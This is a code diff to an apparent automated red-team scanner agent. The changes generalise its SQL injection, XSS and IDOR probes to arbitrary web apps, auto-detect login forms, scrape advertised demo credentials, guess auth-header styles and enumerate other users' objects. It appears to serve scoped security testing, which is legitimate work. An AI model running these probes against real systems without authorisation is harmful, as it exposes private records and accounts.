@@ -61,9 +61,13 @@ class _Page(HTMLParser):
                 "action": a.get("action") or "/",
                 "method": (a.get("method") or "get").lower(),
                 "inputs": [],
+                "pw": [],  # inputs that take a secret (type=password or a password-ish name)
             }
         elif tag in ("input", "textarea") and self._form is not None and a.get("name"):
-            self._form["inputs"].append(a["name"])
+            name = a["name"]
+            self._form["inputs"].append(name)
+            if a.get("type") == "password" or "pass" in name.lower():
+                self._form["pw"].append(name)
 
     def handle_endtag(self, tag):
         if tag == "form" and self._form is not None:
@@ -72,30 +76,53 @@ class _Page(HTMLParser):
 
 
 # --------------------------------------------------------------------- probes
-def _count(resp: requests.Response) -> int | None:
+# Generic signals, so the probes work whether the app answers in JSON or HTML.
+_ROW_MARKERS = ("<li", "<tr", "<ul", "<ol", "<table")
+_ERR = re.compile(r"(?i)unrecognized token|syntax error|database error|sql error|no such column|incomplete input")
+_HIDDEN = re.compile(r"(?i)\b(?:INTERNAL|PRIVATE|SECRET|CONFIDENTIAL|RESTRICTED)[\w-]*")
+
+
+def _result_size(resp: requests.Response) -> int | None:
+    """How many records a listing endpoint returned - from a JSON count/list, or counted HTML rows."""
     try:
-        return int(resp.json().get("count"))
+        data = resp.json()
+        if isinstance(data, dict):
+            if "count" in data:
+                return int(data["count"])
+            for v in data.values():
+                if isinstance(v, list):
+                    return len(v)
+        if isinstance(data, list):
+            return len(data)
     except Exception:
-        return None
+        pass
+    body = resp.text
+    if any(m in body for m in _ROW_MARKERS):
+        return body.count("<li") + body.count("<tr")
+    return None
+
+
+def _hidden_records(resp: requests.Response) -> list[str]:
+    seen: dict[str, None] = {}
+    for m in _HIDDEN.finditer(resp.text):
+        seen.setdefault(m.group(0), None)
+    return list(seen)
 
 
 def probe_sqli(s: requests.Session, base: str, path: str, param: str, payloads: list[str]):
     baseline = s.get(base + path, params={param: "zzqq-nomatch"}, headers=UA, timeout=TIMEOUT)
-    base_n = _count(baseline)
+    base_n = _result_size(baseline)
     if base_n is None:
         return None
     leak = None
     err = s.get(base + path, params={param: "'"}, headers=UA, timeout=TIMEOUT)
-    if err.status_code >= 500 and re.search(r"(?i)unrecognized token|syntax error|database error", err.text):
-        leak = err.json().get("error", "database error")
+    if err.status_code >= 500 and _ERR.search(err.text):
+        leak = (_ERR.search(err.text).group(0))
     for p in payloads:
         r = s.get(base + path, params={param: p}, headers=UA, timeout=TIMEOUT)
-        n = _count(r)
+        n = _result_size(r)
         if r.status_code == 200 and n is not None and n > base_n:
-            hidden = [
-                row["name"] for row in r.json().get("results", [])
-                if str(row.get("name", "")).startswith("INTERNAL")
-            ]
+            hidden = _hidden_records(r)
             ev = f"boolean-based injection: {n} rows returned vs {base_n} for a non-matching term"
             if hidden:
                 ev += f"; hidden records exposed: {', '.join(hidden)}"
@@ -113,53 +140,133 @@ def probe_xss(s: requests.Session, base: str, path: str, param: str, payloads: l
     return None
 
 
-def login(s: requests.Session, base: str, creds: tuple[str, str]) -> str | None:
-    r = s.post(base + "/login", json={"username": creds[0], "password": creds[1]}, headers=UA, timeout=TIMEOUT)
-    return r.json().get("token") if r.status_code == 200 else None
+# Common ways apps name the token in a login response and send it back on later requests.
+_TOKEN_KEYS = ("access_token", "token", "jwt", "id_token", "session_token", "accesstoken", "session")
+_OWNER_KEYS = ("owner", "author", "user", "username", "created_by", "user_id", "account")
+_AUTH_STYLES = (
+    ("Authorization: Bearer", lambda t: {"Authorization": f"Bearer {t}"}),
+    ("X-Token", lambda t: {"X-Token": t}),
+    ("Authorization", lambda t: {"Authorization": t}),
+    ("X-Auth-Token", lambda t: {"X-Auth-Token": t}),
+    ("X-Access-Token", lambda t: {"X-Access-Token": t}),
+)
 
 
-def probe_idor(s: requests.Session, base: str, creds: tuple[str, str], resource: str):
-    token = login(s, base, creds)
+def _extract_token(resp: requests.Response) -> str | None:
+    try:
+        data = resp.json()
+    except Exception:
+        return None
+    if not isinstance(data, dict):
+        return None
+    for key in _TOKEN_KEYS:
+        for k, v in data.items():
+            if k.lower() == key and isinstance(v, str) and v:
+                return v
+    return None
+
+
+def login(s: requests.Session, base: str, creds: tuple[str, str], form: dict) -> str | None:
+    """Sign in through whatever login form recon found, trying form-encoded then JSON bodies."""
+    body = {form["user_field"]: creds[0], form["pw_field"]: creds[1]}
+    for kw in ({"data": body}, {"json": body}):
+        r = s.post(base + form["action"], headers=UA, timeout=TIMEOUT, **kw)
+        if r.status_code == 200:
+            tok = _extract_token(r)
+            if tok:
+                return tok
+    return None
+
+
+def _owner_value(resp: requests.Response):
+    try:
+        d = resp.json()
+    except Exception:
+        return None
+    if not isinstance(d, dict):
+        return None
+    for key in _OWNER_KEYS:
+        for k, v in d.items():
+            if k.lower() == key and isinstance(v, (str, int)):
+                return v
+    return None
+
+
+def _detect_auth_style(s: requests.Session, base: str, resource: str, token: str):
+    """An object we own should load with the right auth header - use that to learn the header style."""
+    for label, build in _AUTH_STYLES:
+        r = s.get(f"{base}{resource}1", headers={**UA, **build(token)}, timeout=TIMEOUT)
+        if r.status_code == 200 and _owner_value(r) is not None:
+            return label, build
+    return None, None
+
+
+def probe_idor(s: requests.Session, base: str, creds: tuple[str, str], resource: str, form: dict):
+    token = login(s, base, creds, form)
     if not token:
+        return None
+    label, build = _detect_auth_style(s, base, resource, token)
+    if build is None:
         return None
     leaked = []
     for i in range(1, 13):
-        r = s.get(f"{base}{resource}{i}", headers={**UA, "X-Token": token}, timeout=TIMEOUT)
+        r = s.get(f"{base}{resource}{i}", headers={**UA, **build(token)}, timeout=TIMEOUT)
         if r.status_code == 200:
-            d = r.json()
-            if d.get("owner") and d["owner"] != creds[0]:
-                leaked.append(d)
+            owner = _owner_value(r)
+            if owner is not None and str(owner) != creds[0]:
+                leaked.append((i, owner))
     if not leaked:
         return None
-    ids = ", ".join(str(d["id"]) for d in leaked)
-    ex = leaked[0]
-    ev = (f"authenticated as '{creds[0]}' but read {len(leaked)} objects owned by others "
-          f"(ids {ids}); e.g. #{ex['id']} owner={ex['owner']} amount={ex.get('amount')}")
-    return {"payload": f"GET {resource}{{1..12}} with {creds[0]}'s token", "evidence": ev}
+    ids = ", ".join(str(i) for i, _ in leaked)
+    ex_id, ex_owner = leaked[0]
+    ev = (f"authenticated as '{creds[0]}' but read {len(leaked)} objects owned by others via "
+          f"{label} (ids {ids}); e.g. #{ex_id} owner={ex_owner}")
+    return {"payload": f"GET {resource}{{1..12}} as {creds[0]} ({label})", "evidence": ev}
 
 
 # ---------------------------------------------------------------------- agent
 class RedAgent(AgentCore):
     role = "red"
 
-    def __init__(self, work_dir: Path | None = None):
+    def __init__(self, work_dir: Path | None = None, credentials: tuple[tuple[str, str], ...] | None = None):
         self.work_dir = work_dir
+        # Test accounts the engagement scope grants (like a real pentest). Red also uses any it finds.
+        self.credentials = credentials if credentials is not None else tuple(config.SCOPE_CREDENTIALS)
 
     def _recon(self, s: requests.Session, base: str) -> dict:
         r = s.get(base + "/", headers=UA, timeout=TIMEOUT)
         page = _Page()
         page.feed(r.text)
-        m = re.search(r"Demo account:\s*(\w+)\s*/\s*([^<\s]+)", r.text)
-        creds = (m.group(1), m.group(2)) if m else None
+
+        # A login form: a POST form with a password-ish field.
+        login_form = None
+        for f in page.forms:
+            if f["method"] == "post" and f["pw"]:
+                pw = f["pw"][0]
+                user = next((n for n in f["inputs"] if n != pw), None)
+                if user:
+                    login_form = {"action": f["action"], "user_field": user, "pw_field": pw}
+                    break
+
+        # Credentials advertised on the page (some demo apps print a "demo account"), as a fallback.
+        m = re.search(r"(?:demo|test)\s+account:?\s*(\w+)\s*/\s*([^<\s]+)", r.text, re.IGNORECASE)
+        page_creds = (m.group(1), m.group(2)) if m else None
+
+        # An object route: a link ending in a numeric id (e.g. /api/invoices/1, /api/v2/notes/2).
         resource = None
         for link in page.links:
-            mm = re.match(r"(/api/\w+/)\d+$", link)
+            mm = re.match(r"^(/[\w/-]*/)(\d+)$", link)
             if mm:
                 resource = mm.group(1)
+                break
+
         get_params = [
             (f["action"], name) for f in page.forms if f["method"] == "get" for name in f["inputs"]
         ]
-        return {"get_params": get_params, "creds": creds, "resource": resource,
+        creds = list(self.credentials)
+        if page_creds and page_creds not in creds:
+            creds.append(page_creds)
+        return {"get_params": get_params, "creds": creds, "login_form": login_form, "resource": resource,
                 "forms": len(page.forms), "links": len(page.links)}
 
     def scan(self, target: str) -> tuple[list[dict], dict]:
@@ -192,12 +299,14 @@ class RedAgent(AgentCore):
             if hit:
                 add("xss", path, param, hit,
                     f"curl -G '{base}{path}' --data-urlencode \"{param}={hit['payload']}\"")
-        if recon["creds"] and recon["resource"]:
-            events.emit("status", "red", f"Logging in as {recon['creds'][0]} and enumerating {recon['resource']}N")
-            hit = probe_idor(s, base, recon["creds"], recon["resource"])
-            if hit:
-                add("idor", recon["resource"] + "{id}", "id", hit,
-                    f"curl -H 'X-Token: <alice-token>' {base}{recon['resource']}3")
+        if recon["creds"] and recon["resource"] and recon["login_form"]:
+            for cred in recon["creds"]:
+                events.emit("status", "red", f"Logging in as {cred[0]} and enumerating {recon['resource']}N")
+                hit = probe_idor(s, base, cred, recon["resource"], recon["login_form"])
+                if hit:
+                    add("idor", recon["resource"] + "{id}", "id", hit,
+                        f"GET {base}{recon['resource']}3 with {cred[0]}'s token")
+                    break
         return findings, recon
 
     def retest(self, target: str, findings: list[dict]) -> list[dict]:
@@ -217,9 +326,12 @@ class RedAgent(AgentCore):
                 payloads = [primary] + variants
                 attempts = len(payloads)
                 hit = probe_xss(s, base, f["endpoint"], f["param"], payloads)
-            elif v == "idor" and recon["creds"] and recon["resource"]:
+            elif v == "idor" and recon["creds"] and recon["resource"] and recon["login_form"]:
                 attempts = 12
-                hit = probe_idor(s, base, recon["creds"], recon["resource"])
+                for cred in recon["creds"]:
+                    hit = probe_idor(s, base, cred, recon["resource"], recon["login_form"])
+                    if hit:
+                        break
             results.append({
                 "finding_id": f["id"], "vuln_type": v, "exploited": bool(hit), "attempts": attempts,
                 "payload": hit["payload"] if hit else None,
